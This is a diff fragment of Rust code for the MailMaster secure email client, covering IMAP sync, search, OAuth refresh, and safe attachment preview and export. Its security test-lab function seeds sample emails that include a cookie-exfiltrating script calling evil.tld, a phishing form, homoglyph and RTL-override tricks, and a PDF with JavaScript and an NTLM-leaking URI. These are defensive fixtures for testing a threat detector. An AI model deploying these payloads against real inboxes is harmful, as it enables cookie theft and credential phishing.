+        .list_folder_uids_with_body(&folder_id)
+        .unwrap_or_default();
+    let own_domain = acc
+        .email
+        .rsplit_once('@')
+        .map(|(_, d)| d.to_ascii_lowercase())
+        .unwrap_or_default();
+    let protected_domains = if own_domain.is_empty() {
+        vec![]
+    } else {
+        vec![own_domain]
+    };
+
+    let (tx, mut rx) = tokio::sync::mpsc::channel(128);
+    let host_s = acc.imap_host.clone();
+    let port = acc.imap_port;
+    let user_s = acc.username.clone();
+    let folder_s = folder_name.clone();
+    let pin = acc.pinned_spki_sha256.clone();
+
+    let producer = tokio::spawn(async move {
+        imap::stream_folder_sync(
+            &host_s,
+            port,
+            &user_s,
+            &imap_auth,
+            &folder_s,
+            sync_window_days,
+            body_limit,
+            skip_header_uids,
+            skip_body_uids,
+            pin,
+            tx,
+        )
+        .await
+    });
+
+    let mut folders_count = 0u32;
+    let mut headers_synced = 0u32;
+    let mut bodies_synced = 0u32;
+    let mut high_risk_flagged = 0u32;
+
+    while let Some(chunk) = rx.recv().await {
+        match chunk {
+            ImapStreamChunk::Status(text) => {
+                let _ = sink.add(SyncStreamEventDto {
+                    event_kind: "status".into(),
+                    status_text: Some(text),
+                    message: None,
+                    folders_count,
+                    headers_synced,
+                    bodies_synced,
+                    high_risk_flagged,
+                });
+            }
+            ImapStreamChunk::Folders(folders) => {
+                folders_count = folders.len() as u32;
+                for f in &folders {
+                    let fid = format!("{}:{}", acc.id, f.imap_name);
+                    let _ = store.upsert_folder(&fid, &acc.id, &f.imap_name, &f.display_name, &f.role, 0, 0);
+                }
+                let _ = sink.add(SyncStreamEventDto {
+                    event_kind: "folders".into(),
+                    status_text: Some(format!("Synced {folders_count} folders")),
+                    message: None,
+                    folders_count,
+                    headers_synced,
+                    bodies_synced,
+                    high_risk_flagged,
+                });
+            }
+            ImapStreamChunk::HeaderMessage(raw) => {
+                if let Ok((summary, _)) = ingest_raw_message(
+                    &store,
+                    &acc,
+                    &folder_name,
+                    &folder_id,
+                    &protected_domains,
+                    &raw,
+                    false,
+                ) {
+                    headers_synced += 1;
+                    let _ = sink.add(SyncStreamEventDto {
+                        event_kind: "message".into(),
+                        status_text: None,
+                        message: Some(summary),
+                        folders_count,
+                        headers_synced,
+                        bodies_synced,
+                        high_risk_flagged,
+                    });
+                }
+            }
+            ImapStreamChunk::FullMessage(raw) => {
+                if let Ok((summary, high)) = ingest_raw_message(
+                    &store,
+                    &acc,
+                    &folder_name,
+                    &folder_id,
+                    &protected_domains,
+                    &raw,
+                    true,
+                ) {
+                    bodies_synced += 1;
+                    if high {
+                        high_risk_flagged += 1;
+                    }
+                    let _ = sink.add(SyncStreamEventDto {
+                        event_kind: "message".into(),
+                        status_text: None,
+                        message: Some(summary),
+                        folders_count,
+                        headers_synced,
+                        bodies_synced,
+                        high_risk_flagged,
+                    });
+                }
+            }
+        }
+    }
+
+    match producer.await {
+        Ok(Ok(())) => {
+            let _ = sink.add(SyncStreamEventDto {
+                event_kind: "done".into(),
+                status_text: Some(format!(
+                    "Synced {headers_synced} headers, scanned {bodies_synced} full messages ({high_risk_flagged} high-risk)"
+                )),
+                message: None,
+                folders_count,
+                headers_synced,
+                bodies_synced,
+                high_risk_flagged,
+            });
+            Ok(())
+        }
+        Ok(Err(err)) => {
+            let _ = sink.add(SyncStreamEventDto {
+                event_kind: "error".into(),
+                status_text: Some(err.clone()),
+                message: None,
+                folders_count,
+                headers_synced,
+                bodies_synced,
+                high_risk_flagged,
+            });
+            Err(err)
+        }
+        Err(join_err) => Err(format!("Sync task crashed: {join_err}")),
+    }
+}
+
+/// High-speed server-side IMAP `UID SEARCH` for finding older messages outside the local sync
+/// window on the fly, streaming headers live and caching them in SQLCipher so tapping any hit
+/// downloads and threat-scans its full body immediately.
+pub async fn stream_search_account_server(
+    account_id: String,
+    folder_name: String,
+    query: String,
+    limit: u32,
+    sink: StreamSink<SyncStreamEventDto>,
+) -> Result<(), String> {
+    let store = get_store()?;
+    let accounts = store.list_accounts().map_err(|e| e.to_string())?;
+    let acc = accounts
+        .into_iter()
+        .find(|a| a.id == account_id)
+        .ok_or_else(|| format!("Account not found: {account_id}"))?;
+    let (imap_auth, _) = resolve_imap_and_smtp_auth(&store, &acc).await?;
+
+    let folder_id = format!("{}:{}", acc.id, folder_name);
+    let display = folder_name
+        .rsplit(['/', '.'])
+        .next()
+        .unwrap_or(&folder_name);
+    let role = if folder_name.eq_ignore_ascii_case("INBOX") {
+        "inbox"
+    } else {
+        "custom"
+    };
+    let _ = store.upsert_folder(&folder_id, &acc.id, &folder_name, display, role, 0, 0);
+
+    let own_domain = acc
+        .email
+        .rsplit_once('@')
+        .map(|(_, d)| d.to_ascii_lowercase())
+        .unwrap_or_default();
+    let protected_domains = if own_domain.is_empty() {
+        vec![]
+    } else {
+        vec![own_domain]
+    };
+
+    let (tx, mut rx) = tokio::sync::mpsc::channel(64);
+    let host_s = acc.imap_host.clone();
+    let port = acc.imap_port;
+    let user_s = acc.username.clone();
+    let folder_s = folder_name.clone();
+    let query_s = query.clone();
+    let pin = acc.pinned_spki_sha256.clone();
+
+    let producer = tokio::spawn(async move {
+        imap::stream_server_search(
+            &host_s,
+            port,
+            &user_s,
+            &imap_auth,
+            &folder_s,
+            &query_s,
+            limit,
+            pin,
+            tx,
+        )
+        .await
+    });
+
+    let mut headers_synced = 0u32;
+    while let Some(chunk) = rx.recv().await {
+        match chunk {
+            ImapStreamChunk::Status(text) => {
+                let _ = sink.add(SyncStreamEventDto {
+                    event_kind: "status".into(),
+                    status_text: Some(text),
+                    message: None,
+                    folders_count: 0,
+                    headers_synced,
+                    bodies_synced: 0,
+                    high_risk_flagged: 0,
+                });
+            }
+            ImapStreamChunk::HeaderMessage(raw) => {
+                if let Ok((summary, _)) = ingest_raw_message(
+                    &store,
+                    &acc,
+                    &folder_name,
+                    &folder_id,
+                    &protected_domains,
+                    &raw,
+                    false,
+                ) {
+                    headers_synced += 1;
+                    let _ = sink.add(SyncStreamEventDto {
+                        event_kind: "message".into(),
+                        status_text: None,
+                        message: Some(summary),
+                        folders_count: 0,
+                        headers_synced,
+                        bodies_synced: 0,
+                        high_risk_flagged: 0,
+                    });
+                }
+            }
+            _ => {}
+        }
+    }
+
+    match producer.await {
+        Ok(Ok(total_hits)) => {
+            let _ = sink.add(SyncStreamEventDto {
+                event_kind: "done".into(),
+                status_text: Some(if total_hits > headers_synced as usize {
+                    format!("Server search: showing {headers_synced} newest of {total_hits} matches in {folder_name}")
+                } else {
+                    format!("Server search: {total_hits} match(es) in {folder_name}")
+                }),
+                message: None,
+                folders_count: 0,
+                headers_synced,
+                bodies_synced: 0,
+                high_risk_flagged: 0,
+            });
+            Ok(())
+        }
+        Ok(Err(err)) => {
+            let _ = sink.add(SyncStreamEventDto {
+                event_kind: "error".into(),
+                status_text: Some(err.clone()),
+                message: None,
+                folders_count: 0,
+                headers_synced,
+                bodies_synced: 0,
+                high_risk_flagged: 0,
+            });
+            Err(err)
+        }
+        Err(join_err) => Err(format!("Server search task crashed: {join_err}")),
+    }
+}
+
+/// On-demand full body fetch for a message tapped before Pass 2 finished downloading it.
+pub async fn fetch_message_body_on_demand(message_id: String) -> Result<MessageDetailDto, String> {
+    let store = get_store()?;
+    let (account_id, folder_name, uid) = store
+        .get_message_imap_locator(&message_id)
+        .map_err(|e| e.to_string())?
+        .ok_or_else(|| format!("Message not found: {message_id}"))?;
+    let acc = store
+        .list_accounts()
+        .map_err(|e| e.to_string())?
+        .into_iter()
+        .find(|a| a.id == account_id)
+        .ok_or_else(|| "Account not found".to_owned())?;
+    let (imap_auth, _) = resolve_imap_and_smtp_auth(&store, &acc).await?;
+
+    let raw = imap::fetch_single_message_by_uid(
+        &acc.imap_host,
+        acc.imap_port,
+        &acc.username,
+        &imap_auth,
+        &folder_name,
+        uid,
+        acc.pinned_spki_sha256.clone(),
+    )
+    .await?;
+
+    let folder_id = format!("{}:{folder_name}", acc.id);
+    let own_domain = acc
+        .email
+        .rsplit_once('@')
+        .map(|(_, d)| d.to_ascii_lowercase())
+        .unwrap_or_default();
+    let protected_domains = if own_domain.is_empty() {
+        vec![]
+    } else {
+        vec![own_domain]
+    };
+    let _ = ingest_raw_message(
+        &store,
+        &acc,
+        &folder_name,
+        &folder_id,
+        &protected_domains,
+        &raw,
+        true,
+    )?;
+
+    get_message_detail(message_id)
+}
+
+/// Resolve fresh IMAP/SMTP authentication for an account:
+/// - For `oauth2` accounts, automatically refreshes expired access tokens via sealed `refresh_token`.
+/// - Falls back cleanly to a stored App Password if present and `auth_method == "password"`.
+async fn resolve_imap_and_smtp_auth(
+    store: &EncryptedStore,
+    acc: &AccountRecord,
+) -> Result<(ImapAuth, SmtpAuth), String> {
+    if acc.auth_method == "oauth2" && acc.has_oauth_tokens {
+        let creds = store
+            .get_oauth_credentials(&acc.id)
+            .map_err(|e| e.to_string())?;
+        let now = chrono::Utc::now().timestamp();
+        let needs_refresh = creds.expires_at.map(|e| e <= now + 120).unwrap_or(false)
+            || creds.access_token.is_none();
+
+        let access = if needs_refresh {
+            let refresh = creds
+                .refresh_token
+                .as_ref()
+                .ok_or_else(|| "OAuth2 access token expired and no refresh token is stored — please sign in again".to_owned())?;
+            let token_url = acc
+                .oauth_token_url
+                .as_deref()
+                .ok_or_else(|| "Missing OAuth2 token URL on account".to_owned())?;
+            let client_id = acc
+                .oauth_client_id
+                .as_deref()
+                .ok_or_else(|| "Missing OAuth2 client ID on account".to_owned())?;
+            let refreshed = oauth2::refresh_access_token(
+                token_url,
+                client_id,
+                creds.client_secret.as_deref().map(|s| s.as_str()),
+                refresh,
+            )
+            .await?;
+            store
+                .update_oauth_tokens(
+                    &acc.id,
+                    &refreshed.access_token,
+                    refreshed.refresh_token.as_deref(),
+                    refreshed.expires_at_unix,
+                )
+                .map_err(|e| e.to_string())?;
+            refreshed.access_token
+        } else {
+            creds
+                .access_token
+                .ok_or_else(|| "Missing sealed OAuth2 access token".to_owned())?
+                .to_string()
+        };
+
+        return Ok((
+            ImapAuth::OAuth2 {
+                access_token: access.clone(),
+                mechanism: acc.oauth_sasl_mechanism.clone(),
+            },
+            SmtpAuth::OAuth2 {
+                access_token: access,
+            },
+        ));
+    }
+
+    let password = store
+        .get_account_password(&acc.id)
+        .map_err(|e| e.to_string())?
+        .ok_or_else(|| "No password / App Password or OAuth token stored for this account".to_owned())?;
+    Ok((
+        ImapAuth::Password(password.to_string()),
+        SmtpAuth::Password(password.to_string()),
+    ))
+}
+
+/// Sync live IMAP folders and newest messages for `account_id`, running every message through
+/// MailMaster's bounded MIME parser, Safe AST sanitizer, threat engine, and encrypted vault!
+pub async fn sync_account_folder(
+    account_id: String,
+    folder_name: String,
+    limit: u32,
+) -> Result<SyncOutcomeDto, String> {
+    let store = get_store()?;
+    let accounts = store.list_accounts().map_err(|e| e.to_string())?;
+    let acc = accounts
+        .into_iter()
+        .find(|a| a.id == account_id)
+        .ok_or_else(|| format!("Account not found: {account_id}"))?;
+    let (imap_auth, _) = resolve_imap_and_smtp_auth(&store, &acc).await?;
+
+    let (folders, raw_msgs) = imap::sync_folder_messages(
+        &acc.imap_host,
+        acc.imap_port,
+        &acc.username,
+        &imap_auth,
+        &folder_name,
+        limit,
+        acc.pinned_spki_sha256.clone(),
+    )
+    .await?;
+
+    for f in &folders {
+        let fid = format!("{}:{}", acc.id, f.imap_name);
+        store
+            .upsert_folder(&fid, &acc.id, &f.imap_name, &f.display_name, &f.role, 0, 0)
+            .map_err(|e| e.to_string())?;
+    }
+
+    let folder_id = format!("{}:{}", acc.id, folder_name);
+    let own_domain = acc
+        .email
+        .rsplit_once('@')
+        .map(|(_, d)| d.to_ascii_lowercase())
+        .unwrap_or_default();
+    let protected_domains = if own_domain.is_empty() {
+        vec![]
+    } else {
+        vec![own_domain]
+    };
+
+    let mut high_risk_flagged = 0u32;
+    let mut synced = 0u32;
+    for raw in &raw_msgs {
+        if let Ok((_summary, is_high)) = ingest_raw_message(
+            &store,
+            &acc,
+            &folder_name,
+            &folder_id,
+            &protected_domains,
+            raw,
+            true,
+        ) {
+            if is_high {
+                high_risk_flagged += 1;
+            }
+            synced += 1;
+        }
+    }
+
+    Ok(SyncOutcomeDto {
+        folders_synced: folders.len() as u32,
+        messages_synced: synced,
+        high_risk_flagged,
+        inbox_folder_id: folder_id,
+    })
+}
+
+/// Seed neutral security-validation test emails through the real MIME/threat/SQLCipher pipeline
+/// (using neutral `example.com` sandbox addresses — never personal user emails).
+pub fn seed_security_threat_lab(account_id: String) -> Result<SyncOutcomeDto, String> {
+    let store = get_store()?;
+    let folder_id = format!("{account_id}:INBOX");
+    store
+        .upsert_folder(&folder_id, &account_id, "INBOX", "Inbox", "inbox", 3, 3)
+        .map_err(|e| e.to_string())?;
+    store
+        .add_trusted_contact("ops@example.com", Some("Security Ops"), "manual")
+        .map_err(|e| e.to_string())?;
+
+    let samples: &[(u32, &[u8])] = &[
+        (
+            9001,
+            concat!(
+                "From: Security Ops <ops@example.com>\r\n",
+                "To: lab@example.com\r\n",
+                "Subject: MailMaster TLS 1.3 & SQLCipher 4 Verified\r\n",
+                "Date: Tue, 01 Dec 2026 14:15:00 -0500\r\n",
+                "Authentication-Results: mail.example.com; spf=pass; dkim=pass; dmarc=pass\r\n",
+                "X-Spamd-Result: default: False [-1.40 / 15.00]; R_DKIM_ALLOW(-0.20)[example.com]; DMARC_POLICY_ALLOW(-0.50)[example.com]; R_SPF_ALLOW(-0.20)\r\n",
+                "Content-Type: text/html; charset=utf-8\r\n\r\n",
+                "<h2>MailMaster Security Core Active</h2>",
+                "<p>Your encrypted SQLCipher 4 vault and <strong>Zero-WebView Safe AST</strong> renderer are active.</p>",
+                "<ul><li>IMAPS 993 TLS 1.3 &amp; OAuth2 PKCE ready</li><li>SMTPS 465 clean EHLO (IPv6/NAT64 safe)</li><li>Remote trackers &amp; hostile attachments quarantined</li></ul>"
+            ).as_bytes(),
+        ),
+        (
+            9002,
+            concat!(
+                "From: \"billing@example.com\" <alerts@\u{0435}xample.com>\r\n",
+                "Reply-To: collect@evil-harvest.tld\r\n",
+                "To: lab@example.com\r\n",
+                "Subject: URGENT: Wire Transfer \u{202E}fdp.exe Verification\r\n",
+                "Date: Tue, 01 Dec 2026 14:22:00 -0500\r\n",
+                "Authentication-Results: mail.example.com; spf=fail; dkim=fail; dmarc=fail\r\n",
+                "X-Spamd-Result: default: True [11.80 / 15.00]; DMARC_POLICY_REJECT(4.00); R_SPF_FAIL(3.00); FORGED_SENDER(2.50); PHISHING(2.30)\r\n",
+                "Content-Type: text/html; charset=utf-8\r\n\r\n",
+                "<html><body>",
+                "<script>fetch('https://evil.tld/exfil?c='+document.cookie)</script>",
+                "<form action='https://evil.tld/login'><input name='pw'/></form>",
+                "<p>Please review your account immediately at <a href='https://evil-phish.tld/login?utm_source=attack&fbclid=999'>https://mail.example.com/billing</a></p>",
+                "<img src='https://u99.ct.sendgrid.net/wf/open?id=secret' width='1' height='1' />",
+                "</body></html>"
+            ).as_bytes(),
+        ),
+        (
+            9003,
+            concat!(
+                "From: Vendor Billing <invoices@unknown-vendor.example>\r\n",
+                "To: lab@example.com\r\n",
+                "Subject: Overdue Statement #44821 (Hostile Attachment Test)\r\n",
+                "Date: Tue, 01 Dec 2026 14:30:00 -0500\r\n",
+                "Authentication-Results: mail.example.com; spf=pass; dkim=none; dmarc=none\r\n",
+                "MIME-Version: 1.0\r\n",
+                "Content-Type: multipart/mixed; boundary=\"BOUND42\"\r\n\r\n",
+                "--BOUND42\r\n",
+                "Content-Type: text/plain; charset=utf-8\r\n\r\n",
+                "Attached is your invoice PDF. Please open immediately.\r\n",
+                "--BOUND42\r\n",
+                "Content-Type: application/pdf; name=\"Statement_44821.pdf\"\r\n",
+                "Content-Disposition: attachment; filename=\"Statement_44821.pdf\"\r\n\r\n",
+                "%PDF-1.7\n1 0 obj << /OpenAction << /S /JavaScript /JS (app.alert('pwn')) >> /URI (file://192.0.2.99/ntlm) >> endobj\r\n",
+                "--BOUND42\r\n",
+                "Content-Type: application/octet-stream; name=\"Receipt.pdf.exe\"\r\n",
+                "Content-Disposition: attachment; filename=\"Receipt.pdf.exe\"\r\n",
+                "Content-Transfer-Encoding: base64\r\n\r\n",
+                "TVqQAABGQUtFX1BFX0hFQURFUg==\r\n",
+                "--BOUND42--\r\n"
+            ).as_bytes(),
+        ),
+    ];
+
+    let protected_domains = vec!["example.com".to_owned()];
+    let mut high_risk = 0u32;
+    for (uid, raw) in samples {
+        let parsed = parse_email_bounded(raw).map_err(|e| e.to_string())?;
+        let from_addr = parsed.from.first().map(|a| a.address.as_str()).unwrap_or("");
+        let from_disp = parsed.from.first().map(|a| a.display_name.as_str()).unwrap_or(from_addr);
+        let known = store.is_known_contact(from_addr).unwrap_or(false);
+        let report = analyze_message(&parsed, Some("mail.example.com"), known, &protected_domains);
+        if report.overall_level >= core_security::ThreatLevel::High {
+            high_risk += 1;
+        }
+        let raw_blob = store
+            .store_quarantine_blob("raw_eml", raw)
+            .ok()
+            .map(|m| m.blob_id);
+        let msg_id = format!("{account_id}:INBOX:{uid}");
+        store
+            .upsert_message(
+                &msg_id,
+                &account_id,
+                &folder_id,
+                *uid,
+                &parsed.subject,
+                from_disp,
+                from_addr,
+                parsed.reply_to.first().map(|a| a.address.as_str()),
+                &serde_json::to_string(&parsed.to).unwrap_or_else(|_| "[]".into()),
+                "[]",
+                parsed.date_unix,
+                &parsed.snippet,
+                &parsed.plain_text,
+                &serde_json::to_string(&parsed.safe_doc).unwrap_or_else(|_| "{}".into()),
+                raw_blob.as_deref(),
+                false,
+                !parsed.attachments.is_empty(),
+                !parsed.safe_doc.blocked_remote_urls.is_empty(),
+                parsed.safe_doc.trackers.len() as i64,
+                report.overall_level.as_str(),
+                &serde_json::to_string(&report).unwrap_or_else(|_| "{}".into()),
+                report.rspamd.as_ref().map(|r| r.score),
+            )
+            .map_err(|e| e.to_string())?;
+    }
+
+    Ok(SyncOutcomeDto {
+        folders_synced: 1,
+        messages_synced: samples.len() as u32,
+        high_risk_flagged: high_risk,
+        inbox_folder_id: folder_id,
+    })
+}
+
+pub fn list_folder_messages(folder_id: String, limit: u32) -> Result<Vec<MessageSummaryDto>, String> {
+    let store = get_store()?;
+    let rows = store
+        .list_folder_messages(&folder_id, limit as usize)
+        .map_err(|e| e.to_string())?;
+    Ok(rows.into_iter().map(Into::into).collect())
+}
+
+pub fn search_encrypted_messages(query: String, limit: u32) -> Result<Vec<MessageSummaryDto>, String> {
+    let store = get_store()?;
+    let rows = store
+        .search_messages(&query, limit as usize)
+        .map_err(|e| e.to_string())?;
+    Ok(rows.into_iter().map(Into::into).collect())
+}
+
+fn parse_email_addresses_json(json_str: &str) -> Vec<String> {
+    serde_json::from_str::<Vec<core_mime::EmailAddress>>(json_str)
+        .unwrap_or_default()
+        .into_iter()
+        .map(|a| a.address)
+        .filter(|a| !a.trim().is_empty())
+        .collect()
+}
+
+pub fn get_message_detail(message_id: String) -> Result<MessageDetailDto, String> {
+    let store = get_store()?;
+    let row = store
+        .get_message_full_detail(&message_id)
+        .map_err(|e| e.to_string())?
+        .ok_or_else(|| format!("Message not found: {message_id}"))?;
+    let sender_images_allowed = store
+        .is_sender_remote_images_allowed(&row.from_address)
+        .unwrap_or(false);
+    Ok(MessageDetailDto {
+        id: row.id,
+        account_id: row.account_id,
+        folder_id: row.folder_id,
+        imap_uid: row.imap_uid,
+        subject: row.subject,
+        from_display: row.from_display,
+        from_address: row.from_address,
+        reply_to: row.reply_to,
+        to_addresses: parse_email_addresses_json(&row.to_json),
+        cc_addresses: parse_email_addresses_json(&row.cc_json),
+        body_text: row.body_text,
+        safe_ast_json: row.safe_ast_json,
+        security_report_json: row.security_report_json,
+        is_read: row.is_read,
+        is_starred: row.is_starred,
+        sender_images_allowed,
+    })
+}
+
+/// Allow or revoke automatic remote image loading for a specific sender email address.
+pub fn set_sender_allow_remote_images(sender_email: String, allow: bool) -> Result<bool, String> {
+    let store = get_store()?;
+    store
+        .set_sender_remote_images_allowed(&sender_email, allow)
+        .map_err(|e| e.to_string())?;
+    Ok(allow)
+}
+
+/// Privacy-preserving opt-in remote image fetch through Rust (no cookies, no Referer,
+/// SSRF IP blocking, 10 MiB cap) + pure-Rust Image CDR PNG transcoding.
+pub async fn fetch_remote_image_safe_png(url: String) -> Result<Vec<u8>, String> {
+    let raw = remote_media::fetch_remote_image_safe(&url).await?;
+    match cdr_transcode_image(&raw) {
+        Ok(png) => Ok(png),
+        Err(e) => Err(format!(
+            "Remote image blocked by Rust CDR sanitizer (unsupported or malformed image): {e}"
+        )),
+    }
+}
+
+/// Load decrypted raw RFC 5322 bytes for `message_id` from `EncryptedBlobVault`,
+/// fetching on demand from IMAP if the full message hasn't been cached yet.
+async fn load_or_fetch_raw_eml(store: &EncryptedStore, message_id: &str) -> Result<Vec<u8>, String> {
+    let row = store
+        .get_message_full_detail(message_id)
+        .map_err(|e| e.to_string())?
+        .ok_or_else(|| format!("Message not found: {message_id}"))?;
+    if let Some(blob_id) = row.raw_eml_blob_id {
+        if let Ok(bytes) = store.read_quarantine_blob(&blob_id, "raw_eml") {
+            return Ok(bytes.to_vec());
+        }
+    }
+    // Fetch full message on demand via IMAP and re-read its newly vaulted blob
+    let _ = fetch_message_body_on_demand(message_id.to_owned()).await?;
+    let updated = store
+        .get_message_full_detail(message_id)
+        .map_err(|e| e.to_string())?
+        .ok_or_else(|| format!("Message not found after fetch: {message_id}"))?;
+    let blob_id = updated
+        .raw_eml_blob_id
+        .ok_or_else(|| "Full raw email payload is unavailable in local vault".to_owned())?;
+    let bytes = store
+        .read_quarantine_blob(&blob_id, "raw_eml")
+        .map_err(|e| e.to_string())?;
+    Ok(bytes.to_vec())
+}
+
+/// Extract an embedded `cid:` inline image from the message's encrypted raw EML and transcode via Rust CDR.
+pub async fn get_inline_cid_image_png(
+    message_id: String,
+    content_id: String,
+) -> Result<Vec<u8>, String> {
+    let store = get_store()?;
+    let raw = load_or_fetch_raw_eml(&store, &message_id).await?;
+    let parsed = parse_email_bounded(&raw).map_err(|e| e.to_string())?;
+    let target_cid = content_id
+        .trim()
+        .trim_start_matches("cid:")
+        .trim_matches(['<', '>'])
+        .to_ascii_lowercase();
+
+    let att = parsed
+        .attachments
+        .iter()
+        .find(|a| {
+            a.content_id
+                .as_deref()
+                .map(|c| c.trim().trim_matches(['<', '>']).eq_ignore_ascii_case(&target_cid))
+                .unwrap_or(false)
+        })
+        .ok_or_else(|| format!("Inline image cid:{target_cid} not found in message"))?;
+
+    cdr_transcode_image(&att.bytes).map_err(|e| format!("Inline image CDR failed: {e}"))
+}
+
+/// Safely preview an attachment inside MailMaster without writing untrusted bytes to disk:
+/// - Images -> pure-Rust CDR transcoded PNG bytes
+/// - Text/JSON/CSV/Log/ICS/VCF -> bounded UTF-8 text preview
+/// - Other binary/PDF/Office -> metadata & risk report so UI can invoke safe OS export/open
+pub async fn preview_message_attachment(
+    message_id: String,
+    attachment_index: u32,
+) -> Result<AttachmentPreviewDto, String> {
+    let store = get_store()?;
+    let raw = load_or_fetch_raw_eml(&store, &message_id).await?;
+    let parsed = parse_email_bounded(&raw).map_err(|e| e.to_string())?;
+    let att = parsed
+        .attachments
+        .get(attachment_index as usize)
+        .ok_or_else(|| format!("Attachment index {attachment_index} not found"))?;
+
+    let rep = inspect_attachment(&att.filename, &att.declared_mime, &att.bytes);
+    let mime = rep
+        .detected_mime
+        .clone()
+        .unwrap_or_else(|| rep.declared_mime.clone());
+
+    if rep.can_safe_preview_cdr {
+        if let Ok(png) = cdr_transcode_image(&att.bytes) {
+            return Ok(AttachmentPreviewDto {
+                filename: rep.filename,
+                mime_type: "image/png".into(),
+                size_bytes: rep.size_bytes as u64,
+                preview_kind: "image_png".into(),
+                png_bytes: Some(png),
+                text_content: None,
+                risk_level: rep.risk_level.as_str().into(),
+                blocked_by_default: rep.blocked_by_default,
+                findings: rep.findings,
+            });
+        }
+    }
+
+    let lower = rep.filename.to_ascii_lowercase();
+    let is_safe_text_ext = [
+        ".txt", ".csv", ".tsv", ".json", ".log", ".md", ".xml", ".ics", ".vcf", ".yaml", ".yml",
+        ".ini", ".conf",
+    ]
+    .iter()
+    .any(|ext| lower.ends_with(ext));
+    let is_safe_text_mime = mime.starts_with("text/plain")
+        || mime == "text/csv"
+        || mime == "application/json"
+        || mime == "text/calendar"
+        || mime == "text/vcard";
+
+    if !rep.blocked_by_default && (is_safe_text_ext || is_safe_text_mime) {
+        let slice = &att.bytes[..att.bytes.len().min(128 * 1024)];
+        let txt = String::from_utf8_lossy(slice).into_owned();
+        return Ok(AttachmentPreviewDto {
+            filename: rep.filename,
+            mime_type: mime,
+            size_bytes: rep.size_bytes as u64,
+            preview_kind: "text".into(),
+            png_bytes: None,
+            text_content: Some(txt),
+            risk_level: rep.risk_level.as_str().into(),
+            blocked_by_default: rep.blocked_by_default,
+            findings: rep.findings,
+        });
+    }
+
+    Ok(AttachmentPreviewDto {
+        filename: rep.filename,
+        mime_type: mime,
+        size_bytes: rep.size_bytes as u64,
+        preview_kind: "binary".into(),
+        png_bytes: None,
+        text_content: None,
+        risk_level: rep.risk_level.as_str().into(),
+        blocked_by_default: rep.blocked_by_default,
+        findings: rep.findings,
+    })
+}
+
+fn sanitize_export_filename(name: &str) -> String {
+    let base = name
+        .rsplit(['/', '\\'])
+        .next()
+        .unwrap_or("attachment.bin")
+        .trim();
+    let mut clean: String = base
+        .chars()
+        .filter(|c| !c.is_control() && !matches!(c, '<' | '>' | ':' | '"' | '/' | '\\' | '|' | '?' | '*'))
+        .take(120)
+        .collect();
+    clean = clean.trim_start_matches('.').trim().to_owned();
+    if clean.is_empty() {
+        "attachment.bin".into()
+    } else {
+        clean
+    }
+}
+
+/// Safely export a decrypted attachment to `dest_dir` (applying Windows Mark-of-the-Web ADS)
+/// so Android `FileProvider` or Windows Shell can open it. Blocks high-risk payloads unless
+/// `allow_risky` is explicitly confirmed by the user.
+pub async fn export_message_attachment(
+    message_id: String,
+    attachment_index: u32,
+    dest_dir: String,
+    allow_risky: bool,
+) -> Result<ExportedAttachmentDto, String> {
+    let store = get_store()?;
+    let raw = load_or_fetch_raw_eml(&store, &message_id).await?;
+    let parsed = parse_email_bounded(&raw).map_err(|e| e.to_string())?;
+    let att = parsed
+        .attachments
+        .get(attachment_index as usize)
+        .ok_or_else(|| format!("Attachment index {attachment_index} not found"))?;
+
+    let rep = inspect_attachment(&att.filename, &att.declared_mime, &att.bytes);
+    if rep.blocked_by_default && !allow_risky {
+        return Err(format!(
+            "Attachment blocked by MailMaster security policy ({}): {}",
+            rep.risk_level.as_str().to_uppercase(),
+            rep.findings.join("; ")
+        ));
+    }
+
+    let safe_name = sanitize_export_filename(&rep.filename);
+    let dir = PathBuf::from(&dest_dir);
+    std::fs::create_dir_all(&dir).map_err(|e| format!("Failed creating export directory: {e}"))?;
+
+    let mut dest_path = dir.join(&safe_name);
+    if dest_path.exists() {
+        let stem = dest_path
+            .file_stem()
+            .and_then(|s| s.to_str())
+            .unwrap_or("attachment");
+        let ext = dest_path.extension().and_then(|e| e.to_str());
+        let suffix = &Uuid::new_v4().to_string()[..6];
+        dest_path = match ext {
+            Some(e) => dir.join(format!("{stem}_{suffix}.{e}")),
+            None => dir.join(format!("{stem}_{suffix}")),
+        };
+    }
+
+    let origin = parsed
+        .from
+        .first()
+        .map(|a| a.address.as_str())
+        .unwrap_or("unknown");
+    export_with_motw(&dest_path, &att.bytes, origin).map_err(|e| e.to_string())?;
+
+    let mime = rep
+        .detected_mime
+        .unwrap_or_else(|| rep.declared_mime);
+    Ok(ExportedAttachmentDto {
+        file_path: dest_path.to_string_lossy().into_owned(),
+        filename: dest_path
+            .file_name()
+            .and_then(|n| n.to_str())
+            .unwrap_or(&safe_name)
+            .to_owned(),
+        mime_type: mime,
+        size_bytes: att.bytes.len() as u64,
+        motw_tagged: cfg!(windows),
+    })
+}
+
+/// Group selected message IDs by their IMAP folder name and return `(folder_name, Vec<(msg_id, uid)>)`.
+fn group_messages_by_folder(
+    store: &EncryptedStore,
+    message_ids: &[String],
+) -> Result<HashMap<String, Vec<(String, u32)>>, String> {
+    let mut grouped: HashMap<String, Vec<(String, u32)>> = HashMap::new();
+    for id in message_ids {
+        if let Some((_acc, folder_name, uid)) = store
+            .get_message_imap_locator(id)
+            .map_err(|e| e.to_string())?
+        {
+            grouped.entry(folder_name).or_default().push((id.clone(), uid));
+        }
+    }
+    Ok(grouped)
+}
+
+/// Move one or more messages to `target_folder_imap_name` on the live IMAP server and update local vault.
+pub async fn move_messages_to_folder(
+    account_id: String,
+    message_ids: Vec<String>,
+    target_folder_imap_name: String,
+) -> Result<u32, String> {
+    if message_ids.is_empty() {
+        return Ok(0);
+    }
+    let store = get_store()?;
+    let acc = store
+        .list_accounts()
+        .map_err(|e| e.to_string())?
+        .into_iter()
+        .find(|a| a.id == account_id)
+        .ok_or_else(|| "Account not found".to_owned())?;
+
+    let grouped = group_messages_by_folder(&store, &message_ids)?;
+    let is_live = acc.has_oauth_tokens || acc.imap_host != "mail.example.com";
+    let imap_auth = if is_live {
+        Some(resolve_imap_and_smtp_auth(&store, &acc).await?.0)
+    } else {
+        None
+    };
+
+    let mut moved_total = 0u32;
+    let mut moved_ids = Vec::new();
+    for (src_folder, items) in grouped {
+        if src_folder.eq_ignore_ascii_case(&target_folder_imap_name) {
+            continue;
+        }
+        let uids: Vec<u32> = items.iter().map(|(_, u)| *u).collect();
+        if let Some(ref auth) = imap_auth {
+            imap::move_messages_by_uid(
+                &acc.imap_host,
+                acc.imap_port,
+                &acc.username,
+                auth,
+                &src_folder,
+                &target_folder_imap_name,
+                &uids,
